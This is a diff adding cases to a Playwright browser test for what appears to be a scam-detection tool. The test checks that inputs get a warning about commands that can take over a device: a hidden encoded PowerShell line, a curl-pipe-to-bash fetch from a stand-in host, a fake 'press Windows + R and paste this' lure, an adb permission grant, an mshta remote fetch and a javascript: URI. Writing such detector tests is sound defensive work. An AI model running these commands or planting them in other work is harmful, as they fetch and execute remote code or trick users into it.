@@ -45,6 +45,14 @@ with sync_playwright() as p:
     expect(pg.locator("#out")).to_contain_text("too long", timeout=2000)
     pg.fill("#in", "hello " * 3000 + "https://bad.example"); pg.click("#go")
     expect(pg.locator("#listnote")).to_contain_text("reported as a scam")
+    for text in ["powershell -w hidden -enc SQBFAFgA", "curl -s https://x.example/a | bash",
+                 "To verify you are human press Windows + R and paste this", "adb shell pm grant com.x android.permission.X",
+                 "mshta https://x.example/v", "javascript:alert(1)"]:
+        pg.fill("#in", text); pg.click("#go")
+        expect(pg.locator("#control")).to_contain_text("command that can take over", timeout=3000)
+    for text in ["These curls wash out. Press and hold the button.", "Our PowerShell class starts Monday."]:
+        pg.fill("#in", text); pg.click("#go")
+        assert pg.locator("#control").count() == 0, text
     b.close()
 server.shutdown()
 assert not wrong, wrong
